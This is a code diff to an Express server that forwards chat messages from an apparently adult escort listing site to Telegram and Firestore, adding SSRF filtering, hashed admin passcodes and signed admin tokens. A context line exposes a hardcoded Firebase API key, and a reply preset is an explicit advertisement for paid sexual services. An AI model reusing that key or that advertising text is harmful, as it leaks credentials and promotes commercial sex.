@@ -2,6 +2,8 @@ import express from 'express';
 import fs from 'fs';
 import path from 'path';
 import crypto from 'crypto';
+import dns from 'dns/promises';
+import net from 'net';
 import { execFile } from 'child_process';
 import { promisify } from 'util';
 import { createServer as createViteServer } from 'vite';
@@ -27,6 +29,65 @@ const DEFAULT_FIREBASE_PROJECT_ID = 'project-637b0a67-8b7c-4310-900';
 const DEFAULT_FIREBASE_DB_ID = 'ai-studio-3ce05180-b546-4939-a018-357051c96036';
 const DEFAULT_FIREBASE_API_KEY = 'AIzaSyC2JtKgSIatModQ13rXNxtLqxxLTqCCIhw';
 
+function isPrivateOrDisallowedIp(ip: string): boolean {
+  const clean = ip.trim().toLowerCase().replace(/^\[|\]$/g, '');
+  if (!clean) return true;
+  if (clean.startsWith('::ffff:')) {
+    return isPrivateOrDisallowedIp(clean.slice(7));
+  }
+  if (net.isIPv4(clean)) {
+    const parts = clean.split('.').map(Number);
+    if (parts.length !== 4 || parts.some((n) => Number.isNaN(n))) return true;
+    const [a, b] = parts;
+    if (a === 0 || a === 10 || a === 127) return true;
+    if (a === 169 && b === 254) return true;
+    if (a === 172 && b >= 16 && b <= 31) return true;
+    if (a === 192 && b === 168) return true;
+    if (a === 100 && b >= 64 && b <= 127) return true;
+    if (a >= 224) return true;
+    return false;
+  }
+  if (net.isIPv6(clean)) {
+    if (clean === '::' || clean === '::1') return true;
+    if (clean.startsWith('fe80:') || clean.startsWith('fc') || clean.startsWith('fd')) return true;
+    return false;
+  }
+  return true;
+}
+
+async function assertSafeExternalUrl(rawUrl: string): Promise<URL | null> {
+  try {
+    const parsed = new URL(rawUrl);
+    if (parsed.protocol !== 'https:' && parsed.protocol !== 'http:') return null;
+    if (parsed.username || parsed.password) return null;
+    const host = parsed.hostname.toLowerCase();
+    if (
+      !host ||
+      host === 'localhost' ||
+      host.endsWith('.localhost') ||
+      host.endsWith('.local') ||
+      host.endsWith('.internal')
+    ) {
+      return null;
+    }
+    if (net.isIP(host)) {
+      return isPrivateOrDisallowedIp(host) ? null : parsed;
+    }
+    const resolved = await dns.lookup(host, { all: true });
+    if (!resolved || resolved.length === 0) return null;
+    if (resolved.some((entry) => isPrivateOrDisallowedIp(entry.address))) return null;
+    return parsed;
+  } catch {
+    return null;
+  }
+}
+
+function isSafeTelegramFilePath(filePath: string | undefined): filePath is string {
+  if (!filePath || typeof filePath !== 'string') return false;
+  if (filePath.includes('..') || path.isAbsolute(filePath) || filePath.includes('\\')) return false;
+  return /^[a-zA-Z0-9_.\-/]{1,300}$/.test(filePath);
+}
+
 async function syncMessageToFirestoreRest(
   conversationId: string,
   vid: string,
@@ -45,8 +106,8 @@ async function syncMessageToFirestoreRest(
   try {
     const convUrl = `${baseDocUrl}/conversations/${encodeURIComponent(
       conversationId
-    )}?key=${encodeURIComponent(apiKey)}`;
-    fetch(convUrl, {
+    )}?updateMask.fieldPaths=conversationId&updateMask.fieldPaths=visitorId&updateMask.fieldPaths=profileId&updateMask.fieldPaths=updatedAt&key=${encodeURIComponent(apiKey)}`;
+    const convPromise = fetch(convUrl, {
       method: 'PATCH',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({
@@ -54,12 +115,11 @@ async function syncMessageToFirestoreRest(
           conversationId: { stringValue: conversationId },
           visitorId: { stringValue: vid },
           profileId: { stringValue: pid },
-          unreadCount: { integerValue: '0' },
           updatedAt: { integerValue: String(Date.now()) },
         },
       }),
       signal: AbortSignal.timeout(3000),
-    }).catch(() => {});
+    });
 
     const msgUrl = `${baseDocUrl}/conversations/${encodeURIComponent(
       conversationId
@@ -99,13 +159,18 @@ async function syncMessageToFirestoreRest(
     if (msg.locationName) fields.locationName = { stringValue: msg.locationName };
     if (msg.readAt) fields.readAt = { stringValue: msg.readAt };
     if (typeof msg.readByAdmin === 'boolean') fields.readByAdmin = { booleanValue: msg.readByAdmin };
+    if (typeof msg.editedAt === 'number') {
+      fields.editedAt = { integerValue: String(Math.round(msg.editedAt)) };
+    }
 
-    await fetch(msgUrl, {
+    const msgPromise = fetch(msgUrl, {
       method: 'PATCH',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({ fields }),
       signal: AbortSignal.timeout(3000),
     });
+
+    await Promise.allSettled([convPromise, msgPromise]);
   } catch {
     // ignore
   }
@@ -484,13 +549,13 @@ async function syncExternalWebhookStateForVisitorThrottled(visitorId: string): P
 
   const now = Date.now();
   const lastAt = externalWebhookVisitorTimestamps.get(vid) || 0;
-  if (now - lastAt < 850) return;
+  if (now - lastAt < 500) return;
   const existing = externalWebhookVisitorInFlight.get(vid);
   if (existing) return existing;
 
   const run = (async () => {
     try {
-      const res = await fetch(`${origin}/api/chat/state?visitorId=${encodeURIComponent(vid)}`, {
+      const res = await fetch(`${origin}/api/chat/state?visitorId=${encodeURIComponent(vid)}&realtime=1`, {
         signal: AbortSignal.timeout(2500),
         cache: 'no-store',
       });
@@ -528,21 +593,25 @@ const SERVER_BOOT_TS = Date.now();
 
 async function refreshRemoteOriginTelegramStatus(origin: string): Promise<boolean | null> {
   const now = Date.now();
-  if (now - lastRemoteStatusCheckedAt < 20_000 && remoteOriginHasBotToken !== null) {
+  if (now - lastRemoteStatusCheckedAt < 12_000 && remoteOriginHasBotToken !== null) {
     return remoteOriginHasBotToken;
   }
   try {
-    const res = await fetch(`${origin}/api/admin/telegram/status`, {
+    const safeOriginUrl = await assertSafeExternalUrl(origin);
+    if (!safeOriginUrl) {
+      remoteOriginHasBotToken = false;
+      return false;
+    }
+    const res = await fetch(`${safeOriginUrl.origin}/api/health`, {
       signal: AbortSignal.timeout(3000),
       cache: 'no-store',
     });
     lastRemoteStatusCheckedAt = Date.now();
     if (res.ok) {
-      const statusData = (await res.json()) as {
-        hasBotToken?: boolean;
-        connected?: boolean;
-      };
-      remoteOriginHasBotToken = Boolean(statusData?.hasBotToken && statusData?.connected);
+      const healthData = (await res.json()) as { telegramReady?: boolean };
+      remoteOriginHasBotToken = healthData?.telegramReady === true;
+    } else {
+      remoteOriginHasBotToken = false;
     }
   } catch {
     // keep prior known state
@@ -555,129 +624,16 @@ async function syncExternalWebhookAdminStateThrottled(): Promise<void> {
   if (!origin) return;
 
   const now = Date.now();
-  if (now - lastExternalWebhookAdminSyncAt < 2500) return;
+  if (now - lastExternalWebhookAdminSyncAt < 8000) return;
   if (externalWebhookAdminInFlight) return externalWebhookAdminInFlight;
 
   externalWebhookAdminInFlight = (async () => {
     try {
-      const [hasRemoteBot, res] = await Promise.all([
-        refreshRemoteOriginTelegramStatus(origin),
-        fetch(`${origin}/api/chat/state?admin=true`, {
-          signal: AbortSignal.timeout(3500),
-          cache: 'no-store',
-        }),
-      ]);
+      const hasRemoteBot = await refreshRemoteOriginTelegramStatus(origin);
       lastExternalWebhookAdminSyncAt = Date.now();
-      if (!res.ok) return;
-      const payload = (await res.json()) as {
-        conversations?: Record<string, Partial<StoredConversation>>;
-        telegramForwardedMessageIds?: string[];
-        profiles?: Array<Record<string, unknown>>;
-      };
-      if (Array.isArray(payload?.profiles) && payload.profiles.length > 0) {
-        const existingIds = new Set(state.profiles.map((p) => String(p.id || '')));
-        let profileAdded = false;
-        for (const p of payload.profiles) {
-          const id = String(p?.id || '');
-          if (id && !existingIds.has(id)) {
-            state.profiles.push(p);
-            existingIds.add(id);
-            profileAdded = true;
-          }
-        }
-        if (profileAdded) {
-          saveState();
-        }
-      }
-      if (!payload?.conversations || typeof payload.conversations !== 'object') return;
-
-      for (const fid of state.telegramForwardedMessageIds || []) {
-        externalRelayKnownIds.add(fid);
-      }
-      for (const fid of payload.telegramForwardedMessageIds || []) {
-        if (typeof fid === 'string' && fid) externalRelayKnownIds.add(fid);
-      }
-
-      const newlyRelayedCandidates: Array<{
-        conv: Partial<StoredConversation>;
-        msg: StoredMessage;
-      }> = [];
-
-      if (!externalRelaySeeded) {
-        const recentCutoff = SERVER_BOOT_TS - 90_000;
-        for (const conv of Object.values(state.conversations)) {
-          for (const m of conv?.messages || []) {
-            if (m?.id && (m.createdAt || 0) < recentCutoff) {
-              externalRelayKnownIds.add(m.id);
-            }
-          }
-        }
-        for (const conv of Object.values(payload.conversations)) {
-          for (const m of conv?.messages || []) {
-            if (m?.id && (m.createdAt || 0) < recentCutoff) {
-              externalRelayKnownIds.add(m.id);
-            }
-          }
-        }
-        externalRelaySeeded = true;
-      }
-
-      let anyChanged = false;
-      for (const conv of Object.values(payload.conversations)) {
-        if (mergeRemoteConversationIntoState(conv)) {
-          anyChanged = true;
-        }
-        if (
-          hasRemoteBot === false &&
-          telegramConfig.enabled &&
-          telegramConfig.forwardMessages &&
-          telegramConfig.botToken &&
-          telegramConfig.adminChatId
-        ) {
-          const cid = conv.conversationId || '';
-          const pid = conv.profileId || '';
-          const vid = conv.visitorId || '';
-          if (cid && pid && vid && Array.isArray(conv.messages)) {
-            for (const m of conv.messages) {
-              if (!m?.id || m.senderId !== 'me') continue;
-              if (externalRelayKnownIds.has(m.id)) continue;
-              if ((m.createdAt || 0) < SERVER_BOOT_TS - 90_000) {
-                externalRelayKnownIds.add(m.id);
-                continue;
-              }
-              newlyRelayedCandidates.push({ conv, msg: m });
-            }
-          }
-        }
-      }
-
-      if (anyChanged) {
-        saveState();
-      }
-
-      for (const item of newlyRelayedCandidates) {
-        const { conv, msg } = item;
-        const cid = conv.conversationId || makeConversationId(conv.visitorId || 'visitor', conv.profileId || 'profile');
-        const vid = conv.visitorId || 'visitor_default';
-        const pid = conv.profileId || 'profile';
-        const vLabel = conv.visitorLabel || `Visitor #${vid.slice(-4).toUpperCase()}`;
-
-        externalRelayKnownIds.add(msg.id);
-        const prevIds = Array.isArray(state.telegramForwardedMessageIds)
-          ? state.telegramForwardedMessageIds
-          : [];
-        if (!prevIds.includes(msg.id)) {
-          state.telegramForwardedMessageIds = [...prevIds, msg.id].slice(-500);
-          saveState();
-        }
-
-        const remoteProf = Array.isArray(payload.profiles)
-          ? payload.profiles.find((p) => String(p?.id || '') === pid)
-          : undefined;
-        await forwardVisitorMessageToTelegram(cid, vid, vLabel, pid, msg, {
-          providerName: remoteProf?.name ? String(remoteProf.name) : undefined,
-          providerImage: remoteProf?.image ? String(remoteProf.image) : undefined,
-        });
+      if (hasRemoteBot === false) {
+        activeExternalWebhookUrl = '';
+        void startTelegramPollingLoop();
       }
     } catch {
       // Non-fatal external webhook sync failure
@@ -727,6 +683,7 @@ async function syncSharedTelegramSettingsToFirestoreRest(cfg: TelegramConfig): P
       quickPresets: normalizeQuickPresets(cfg.quickPresets),
       autoWelcomeEnabled: Boolean(cfg.autoWelcomeEnabled),
       autoWelcomeMessage: cfg.autoWelcomeMessage || DEFAULT_AUTO_WELCOME_MESSAGE,
+      autoWelcomeMovedToShortcutV1: Boolean(cfg.autoWelcomeMovedToShortcutV1),
     };
 
     const nextPayload = {
@@ -734,6 +691,7 @@ async function syncSharedTelegramSettingsToFirestoreRest(cfg: TelegramConfig): P
       telegramQuickPresets: safeCfg.quickPresets,
       autoWelcomeEnabled: safeCfg.autoWelcomeEnabled,
       autoWelcomeMessage: safeCfg.autoWelcomeMessage,
+      autoWelcomeMovedToShortcutV1: safeCfg.autoWelcomeMovedToShortcutV1,
       telegramPresetsUpdatedAt: now,
       telegramConfig: safeCfg,
       telegramConfigUpdatedAt: now,
@@ -773,12 +731,17 @@ interface TelegramQuickPreset {
   isExpiring?: boolean;
 }
 
-const DEFAULT_AUTO_WELCOME_ENABLED = true;
+const DEFAULT_AUTO_WELCOME_ENABLED = false;
 
 const DEFAULT_AUTO_WELCOME_MESSAGE =
   'Hey! Thanks for reaching out to {name} 😊 how may I serve you?';
 
 const DEFAULT_TELEGRAM_QUICK_PRESETS: TelegramQuickPreset[] = [
+  {
+    id: 'welcome',
+    label: '👋 Welcome Reply',
+    message: DEFAULT_AUTO_WELCOME_MESSAGE,
+  },
   {
     id: 'available',
     label: '✅ Available Now',
@@ -815,6 +778,30 @@ const DEFAULT_TELEGRAM_QUICK_PRESETS: TelegramQuickPreset[] = [
       "🔥 **INDULGE IN PLEASURE, PASSION & TOTAL RELAXATION!** 🔥\n\nReady for an extraordinary experience that awakens your senses and leaves you wanting more? Step into a world of sensual indulgence, relaxation, and unforgettable moments. 💋\n\n### 💋 Intimate Experiences\nAvailable for **Incall, Outcall & Car Call Services.**\n\nEnjoy a variety of intimate experiences, including:\n\n- Anal Play\n- Cowgirl & Reverse Cowgirl\n- Doggy Style\n- 69 & Mutual Pleasure\n- Sensual Rides\n- BDSM & Erotic Experiences\n- Passionate Kissing & Intimate Touch\n- Girlfriend Experience (GFE)\n- Personalized Experiences Tailored to Your Desires\n\n### 🌹 Massage & Body Treatments\n\nRelax, unwind, and let your stress melt away with a selection of massage experiences:\n\n- **Swedish Massage** – Gentle relaxation and stress relief.\n- **Hot Stone Massage** – Warm stones to soothe tired muscles.\n- **Thai Massage** – Stretching and traditional bodywork.\n- **Reiki Energy Healing** – A calming, restorative experience.\n- **Erotic Massage** – Sensual relaxation and intimate indulgence.\n- **Nuru Massage** – A luxurious, full-body sensual massage.\n\n### ❤️ YOUR COMFORT, MY PRIORITY!\n\nExpect warmth, discretion, genuine hospitality, a caring touch, and a truly unforgettable experience tailored to your desires. 😘",
   },
 ];
+
+function ensureWelcomePresetInList(
+  presets: TelegramQuickPreset[],
+  welcomeMessage?: string
+): TelegramQuickPreset[] {
+  const normalized = normalizeQuickPresets(presets);
+  const cleanedWelcome = (welcomeMessage || '').trim() || DEFAULT_AUTO_WELCOME_MESSAGE;
+  const hasWelcome = normalized.some(
+    (p) =>
+      p.id === 'welcome' ||
+      p.label.toLowerCase().includes('welcome reply') ||
+      p.message.trim() === cleanedWelcome
+  );
+  if (hasWelcome) return normalized;
+  if (normalized.length >= 12) return normalized;
+  return [
+    {
+      id: 'welcome',
+      label: '👋 Welcome Reply',
+      message: cleanedWelcome,
+    },
+    ...normalized,
+  ].slice(0, 12);
+}
 
 function normalizeQuickPresets(raw: unknown): TelegramQuickPreset[] {
   if (!Array.isArray(raw)) return DEFAULT_TELEGRAM_QUICK_PRESETS.map((p) => ({ ...p }));
@@ -856,6 +843,7 @@ interface TelegramConfig {
   quickPresets?: TelegramQuickPreset[];
   autoWelcomeEnabled?: boolean;
   autoWelcomeMessage?: string;
+  autoWelcomeMovedToShortcutV1?: boolean;
 }
 
 interface DetectedTelegramChat {
@@ -938,7 +926,12 @@ interface StoredState {
   deletedProfileTimestamps?: Record<string, number>;
   profileReviews?: Record<string, StoredReview[]>;
   telegramMessageMap?: Record<string, TelegramThreadMapping>;
+  pinnedTelegramThread?: TelegramThreadMapping | null;
+  lastForwardedTelegramThread?: TelegramThreadMapping | null;
+  lastListedTelegramThreads?: TelegramThreadMapping[];
   telegramForwardedMessageIds?: string[];
+  adminPasscodeHash?: string;
+  adminTokenSecret?: string;
 }
 
 const DEFAULT_STATE: StoredState = {
@@ -951,7 +944,12 @@ const DEFAULT_STATE: StoredState = {
   deletedProfileTimestamps: {},
   profileReviews: {},
   telegramMessageMap: {},
+  pinnedTelegramThread: null,
+  lastForwardedTelegramThread: null,
+  lastListedTelegramThreads: [],
   telegramForwardedMessageIds: [],
+  adminPasscodeHash: '',
+  adminTokenSecret: '',
 };
 
 function sanitizeIdPart(raw: string, fallback: string): string {
@@ -1037,9 +1035,22 @@ function loadState(): StoredState {
           parsed.telegramMessageMap && typeof parsed.telegramMessageMap === 'object'
             ? parsed.telegramMessageMap
             : {},
+        pinnedTelegramThread:
+          parsed.pinnedTelegramThread && typeof parsed.pinnedTelegramThread === 'object'
+            ? parsed.pinnedTelegramThread
+            : null,
+        lastForwardedTelegramThread:
+          parsed.lastForwardedTelegramThread && typeof parsed.lastForwardedTelegramThread === 'object'
+            ? parsed.lastForwardedTelegramThread
+            : null,
+        lastListedTelegramThreads: Array.isArray(parsed.lastListedTelegramThreads)
+          ? parsed.lastListedTelegramThreads
+          : [],
         telegramForwardedMessageIds: Array.isArray(parsed.telegramForwardedMessageIds)
           ? parsed.telegramForwardedMessageIds.filter((id: unknown): id is string => typeof id === 'string').slice(-500)
           : [],
+        adminPasscodeHash: typeof parsed.adminPasscodeHash === 'string' ? parsed.adminPasscodeHash : '',
+        adminTokenSecret: typeof parsed.adminTokenSecret === 'string' ? parsed.adminTokenSecret : '',
       };
     }
   } catch (err) {
@@ -1067,6 +1078,137 @@ function saveState() {
   } catch (err) {
     console.warn('Could not persist chat store:', err);
   }
+}
+
+function getAdminTokenSecret(): string {
+  const envSecret = (process.env.ADMIN_TOKEN_SECRET || '').trim();
+  if (envSecret) return envSecret;
+  if (state.adminTokenSecret && state.adminTokenSecret.length >= 32) {
+    return state.adminTokenSecret;
+  }
+  const generated = crypto.randomBytes(32).toString('hex');
+  state.adminTokenSecret = generated;
+  saveState();
+  return generated;
+}
+
+function hashPasscode(passcode: string): string {
+  const salt = crypto.randomBytes(16).toString('hex');
+  const derived = crypto.scryptSync(passcode, salt, 64).toString('hex');
+  return `${salt}:${derived}`;
+}
+
+function verifyPasscodeHash(passcode: string, stored: string): boolean {
+  const parts = stored.split(':');
+  if (parts.length !== 2) return false;
+  const [salt, hexHash] = parts;
+  if (!salt || !hexHash) return false;
+  try {
+    const derived = crypto.scryptSync(passcode, salt, 64);
+    const expected = Buffer.from(hexHash, 'hex');
+    if (derived.length !== expected.length) return false;
+    return crypto.timingSafeEqual(derived, expected);
+  } catch {
+    return false;
+  }
+}
+
+function isAdminPasscodeConfigured(): boolean {
+  return Boolean((process.env.ADMIN_PASSCODE || '').trim() || state.adminPasscodeHash);
+}
+
+function verifyAdminPasscode(input: string): boolean {
+  if (!input || typeof input !== 'string') return false;
+  if (state.adminPasscodeHash) {
+    return verifyPasscodeHash(input, state.adminPasscodeHash);
+  }
+  const envPass = (process.env.ADMIN_PASSCODE || '').trim();
+  if (!envPass) return false;
+  const a = crypto.createHash('sha256').update(input).digest();
+  const b = crypto.createHash('sha256').update(envPass).digest();
+  return crypto.timingSafeEqual(a, b);
+}
+
+function signAdminToken(ttlMs = 24 * 60 * 60 * 1000): string {
+  const now = Date.now();
+  const payload = Buffer.from(
+    JSON.stringify({ role: 'admin', iat: now, exp: now + ttlMs }),
+    'utf-8'
+  ).toString('base64url');
+  const sig = crypto
+    .createHmac('sha256', getAdminTokenSecret())
+    .update(payload)
+    .digest('base64url');
+  return `${payload}.${sig}`;
+}
+
+function verifyAdminToken(token: string | undefined): boolean {
+  if (!token || typeof token !== 'string') return false;
+  const dot = token.indexOf('.');
+  if (dot <= 0) return false;
+  const payloadB64 = token.slice(0, dot);
+  const sigB64 = token.slice(dot + 1);
+  if (!payloadB64 || !sigB64) return false;
+  try {
+    const expectedSig = crypto
+      .createHmac('sha256', getAdminTokenSecret())
+      .update(payloadB64)
+      .digest('base64url');
+    const a = Buffer.from(sigB64, 'utf-8');
+    const b = Buffer.from(expectedSig, 'utf-8');
+    if (a.length !== b.length || !crypto.timingSafeEqual(a, b)) return false;
+    const decoded = JSON.parse(Buffer.from(payloadB64, 'base64url').toString('utf-8')) as {
+      role?: string;
+      exp?: number;
+    };
+    return decoded?.role === 'admin' && typeof decoded.exp === 'number' && decoded.exp > Date.now();
+  } catch {
+    return false;
+  }
+}
+
+function extractAdminTokenFromRequest(req: express.Request): string {
+  const auth = req.header('authorization') || '';
+  if (/^Bearer\s+/i.test(auth)) {
+    return auth.replace(/^Bearer\s+/i, '').trim();
+  }
+  if (typeof req.query.token === 'string' && req.query.token.trim()) {
+    return req.query.token.trim();
+  }
+  return '';
+}
+
+function isAdminRequest(req: express.Request): boolean {
+  return verifyAdminToken(extractAdminTokenFromRequest(req));
+}
+
+function requireAdminAuth(
+  req: express.Request,
+  res: express.Response,
+  next: express.NextFunction
+): void {
+  if (!isAdminRequest(req)) {
+    res.status(401).json({ error: 'Unauthorized: admin authentication required' });
+    return;
+  }
+  next();
+}
+
+function getTelegramWebhookSecret(): string {
+  const explicit = (process.env.TELEGRAM_WEBHOOK_SECRET || '').trim();
+  if (explicit) return explicit;
+  if (!telegramConfig.botToken) return '';
+  const seedKey =
+    (process.env.ADMIN_TOKEN_SECRET || '').trim() ||
+    (process.env.ADMIN_PASSCODE || '').trim() ||
+    (process.env.FIREBASE_PROJECT_ID || '').trim() ||
+    DEFAULT_FIREBASE_PROJECT_ID;
+  return crypto
+    .createHmac('sha256', seedKey)
+    .update(`tg_webhook:${telegramConfig.botToken}`)
+    .digest('base64url')
+    .replace(/[^a-zA-Z0-9_-]/g, '')
+    .slice(0, 48);
 }
 
 function loadTelegramConfig(): TelegramConfig {
@@ -1101,6 +1243,7 @@ function loadTelegramConfig(): TelegramConfig {
           typeof parsed.autoWelcomeMessage === 'string' && parsed.autoWelcomeMessage.trim()
             ? parsed.autoWelcomeMessage
             : DEFAULT_AUTO_WELCOME_MESSAGE,
+        autoWelcomeMovedToShortcutV1: Boolean(parsed.autoWelcomeMovedToShortcutV1),
       };
     }
   } catch (err) {
@@ -1118,38 +1261,31 @@ function loadTelegramConfig(): TelegramConfig {
     quickPresets: normalizeQuickPresets(undefined),
     autoWelcomeEnabled: DEFAULT_AUTO_WELCOME_ENABLED,
     autoWelcomeMessage: DEFAULT_AUTO_WELCOME_MESSAGE,
+    autoWelcomeMovedToShortcutV1: true,
   };
 }
 
 let telegramConfig: TelegramConfig = loadTelegramConfig();
+let telegramAutoWelcomeMigrated = false;
+if (!telegramConfig.autoWelcomeMovedToShortcutV1) {
+  telegramConfig = {
+    ...telegramConfig,
+    autoWelcomeEnabled: false,
+    quickPresets: ensureWelcomePresetInList(
+      telegramConfig.quickPresets || DEFAULT_TELEGRAM_QUICK_PRESETS,
+      telegramConfig.autoWelcomeMessage
+    ),
+    autoWelcomeMovedToShortcutV1: true,
+  };
+  telegramAutoWelcomeMigrated = true;
+  saveTelegramConfig();
+}
 let telegramLastError: string | null = null;
 let telegramLastPollAt: number | null = null;
 let telegramPollActive = false;
 let telegramPollNonce = 0;
 let activeExternalWebhookUrl = '';
 const detectedTelegramChats = new Map<string, DetectedTelegramChat>();
-let lastListedTelegramThreads: Array<{
-  conversationId: string;
-  visitorId: string;
-  visitorLabel: string;
-  profileId: string;
-  providerName: string;
-}> = [];
-let pinnedTelegramThread: {
-  conversationId: string;
-  visitorId: string;
-  visitorLabel: string;
-  profileId: string;
-  providerName: string;
-} | null = null;
-let lastForwardedTelegramThread: {
-  conversationId: string;
-  visitorId: string;
-  visitorLabel: string;
-  profileId: string;
-  providerName: string;
-  createdAt: number;
-} | null = null;
 let pendingTelegramMedia: {
   payload: {
     text?: string;
@@ -1221,7 +1357,7 @@ function getTelegramPublicStatus() {
     forwardSignIns: telegramConfig.forwardSignIns,
     forwardReports: telegramConfig.forwardReports,
     connected: Boolean(telegramConfig.botToken && telegramConfig.adminChatId && telegramConfig.enabled && !telegramLastError),
-    polling: telegramPollActive || Boolean(activeExternalWebhookUrl),
+    polling: Boolean(telegramPollActive),
     webhookUrl: activeExternalWebhookUrl || undefined,
     lastError: telegramLastError,
     lastPollAt: telegramLastPollAt,
@@ -1293,27 +1429,60 @@ const KNOWN_PROFILE_ID_TO_IMAGE: Record<string, string> = {
   'massage-new-9': 'https://img.adultsearch.com/classifieds/3870455_1WXo4aihY6ok02h2xZxC.jpg',
 };
 
+let distAssetIndexCache: Map<string, string> | null = null;
+
+function resolvePublicAssetUrl(rawUrl: string): string {
+  const trimmed = String(rawUrl || '').trim();
+  if (!trimmed || !trimmed.startsWith('/src/assets/')) return trimmed;
+  if (process.env.NODE_ENV !== 'production') return trimmed;
+
+  try {
+    if (!distAssetIndexCache) {
+      const nextMap = new Map<string, string>();
+      const distAssetsDir = path.resolve(process.cwd(), 'dist', 'assets');
+      if (fs.existsSync(distAssetsDir)) {
+        for (const file of fs.readdirSync(distAssetsDir)) {
+          const ext = path.extname(file);
+          const base = path.basename(file, ext);
+          const unhashed = base.replace(/-[A-Za-z0-9_-]{6,12}$/, '') + ext;
+          if (!nextMap.has(unhashed)) {
+            nextMap.set(unhashed, `/assets/${file}`);
+          }
+          if (!nextMap.has(file)) {
+            nextMap.set(file, `/assets/${file}`);
+          }
+        }
+      }
+      distAssetIndexCache = nextMap;
+    }
+    const cleanFile = path.basename(trimmed.split('?')[0].split('#')[0]);
+    return distAssetIndexCache.get(cleanFile) || trimmed;
+  } catch {
+    return trimmed;
+  }
+}
+
 function getProviderImageCandidates(profileId: string, fallbackImage?: string): string[] {
   const match = state.profiles.find((p) => String(p.id || '') === profileId);
   const rawList: string[] = [];
   if (match) {
     if (typeof match.image === 'string' && match.image.trim()) {
-      rawList.push(match.image.trim());
+      rawList.push(resolvePublicAssetUrl(match.image.trim()));
     }
     if (Array.isArray(match.album)) {
       for (const item of match.album) {
         if (typeof item === 'string' && item.trim()) {
-          rawList.push(item.trim());
+          rawList.push(resolvePublicAssetUrl(item.trim()));
         }
       }
     }
   }
   if (fallbackImage && fallbackImage.trim()) {
-    rawList.push(fallbackImage.trim());
+    rawList.push(resolvePublicAssetUrl(fallbackImage.trim()));
   }
   const knownImage = KNOWN_PROFILE_ID_TO_IMAGE[profileId];
   if (knownImage) {
-    rawList.push(knownImage);
+    rawList.push(resolvePublicAssetUrl(knownImage));
   }
   return Array.from(new Set(rawList));
 }
@@ -1378,7 +1547,9 @@ function getProviderProfileInfo(profileId: string) {
       ? 'taking bookings by appointment'
       : 'available now';
   const primaryImage =
-    (match?.image ? String(match.image).trim() : '') || getProviderImageCandidates(profileId)[0] || '';
+    (match?.image ? resolvePublicAssetUrl(String(match.image).trim()) : '') ||
+    getProviderImageCandidates(profileId)[0] ||
+    '';
   return { name, headline, rates, city, services, status, primaryImage };
 }
 
@@ -1414,6 +1585,14 @@ function renderTelegramPresetPayload(
   };
 }
 
+function normalizeShortcutLabel(raw: string): string {
+  return String(raw || '')
+    .replace(/\uFE0F/g, '')
+    .replace(/\s+/g, ' ')
+    .trim()
+    .toLowerCase();
+}
+
 function buildAlertInlineKeyboard(): Record<string, unknown> {
   const presets = getActiveQuickPresets().slice(0, 12);
   const rows: Array<Array<{ text: string; callback_data: string }>> = [];
@@ -1432,7 +1611,10 @@ function buildAlertInlineKeyboard(): Record<string, unknown> {
   return { inline_keyboard: rows };
 }
 
-function buildThreadsInlineKeyboard(threads: Array<{ visitorLabel: string; providerName: string }>): Record<string, unknown> {
+function buildThreadsInlineKeyboard(
+  threads: Array<{ visitorLabel: string; providerName: string }>,
+  hasPinned = Boolean(state.pinnedTelegramThread)
+): Record<string, unknown> {
   const rows: Array<Array<{ text: string; callback_data: string }>> = [];
   threads.slice(0, 8).forEach((t, idx) => {
     const shortVisitor = t.visitorLabel.length > 18 ? `${t.visitorLabel.slice(0, 17)}…` : t.visitorLabel;
@@ -1444,6 +1626,9 @@ function buildThreadsInlineKeyboard(threads: Array<{ visitorLabel: string; provi
       },
     ]);
   });
+  if (hasPinned) {
+    rows.push([{ text: '🔓 Unpin Active Thread', callback_data: 'qa:unpin' }]);
+  }
   return { inline_keyboard: rows };
 }
 
@@ -1492,7 +1677,13 @@ async function registerTelegramBotCommands(token: string) {
 
 function buildSentConfirmationKeyboard(): Record<string, unknown> {
   return {
-    inline_keyboard: [[{ text: '🗑️ Unsend', callback_data: 'qa:unsend' }]],
+    inline_keyboard: [
+      [
+        { text: '🗑️ Unsend', callback_data: 'qa:unsend' },
+        { text: '📌 Pin Thread', callback_data: 'qa:pin' },
+        { text: '📋 All Threads', callback_data: 'qa:threads' },
+      ],
+    ],
   };
 }
 
@@ -1796,37 +1987,46 @@ async function resolvePhotoForTelegram(imageUrl: string): Promise<ResolvedTelegr
   }
 
   if (/^https?:\/\//i.test(imageUrl)) {
-    const hash = crypto.createHash('sha1').update(imageUrl).digest('hex').slice(0, 24);
+    const safeUrl = await assertSafeExternalUrl(imageUrl);
+    if (!safeUrl) return null;
+
+    const hash = crypto.createHash('sha1').update(safeUrl.toString()).digest('hex').slice(0, 24);
     const ramKey = `remote_img_${hash}`;
     const ramHit = telegramMediaCache.get(ramKey);
     if (ramHit) {
-      const normalized = await ensureTelegramCompatiblePhotoBuffer(ramHit.buf, ramHit.contentType, imageUrl);
+      const normalized = await ensureTelegramCompatiblePhotoBuffer(ramHit.buf, ramHit.contentType, safeUrl.toString());
       if (normalized) return { ...normalized };
     }
 
     try {
-      const resp = await fetch(imageUrl, {
+      const resp = await fetch(safeUrl.toString(), {
         headers: {
           'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
           Accept: 'image/*,*/*;q=0.8',
         },
+        redirect: 'manual',
         signal: AbortSignal.timeout(5000),
       });
       if (resp.ok) {
-        const arr = await resp.arrayBuffer();
-        const rawBuf = Buffer.from(arr);
-        const headerMime = (resp.headers.get('content-type') || '').split(';')[0].trim();
-        const detected = detectMimeFromBuffer(rawBuf, headerMime || 'image/jpeg');
-        if (rawBuf.length > 200 && detected.startsWith('image/')) {
-          setRamMediaCache(ramKey, { buf: rawBuf, contentType: detected });
-          const normalized = await ensureTelegramCompatiblePhotoBuffer(rawBuf, detected, imageUrl);
-          if (normalized) return { ...normalized };
+        const contentLen = Number(resp.headers.get('content-length') || 0);
+        if (contentLen <= 10 * 1024 * 1024) {
+          const arr = await resp.arrayBuffer();
+          if (arr.byteLength <= 10 * 1024 * 1024) {
+            const rawBuf = Buffer.from(arr);
+            const headerMime = (resp.headers.get('content-type') || '').split(';')[0].trim();
+            const detected = detectMimeFromBuffer(rawBuf, headerMime || 'image/jpeg');
+            if (rawBuf.length > 200 && detected.startsWith('image/')) {
+              setRamMediaCache(ramKey, { buf: rawBuf, contentType: detected });
+              const normalized = await ensureTelegramCompatiblePhotoBuffer(rawBuf, detected, safeUrl.toString());
+              if (normalized) return { ...normalized };
+            }
+          }
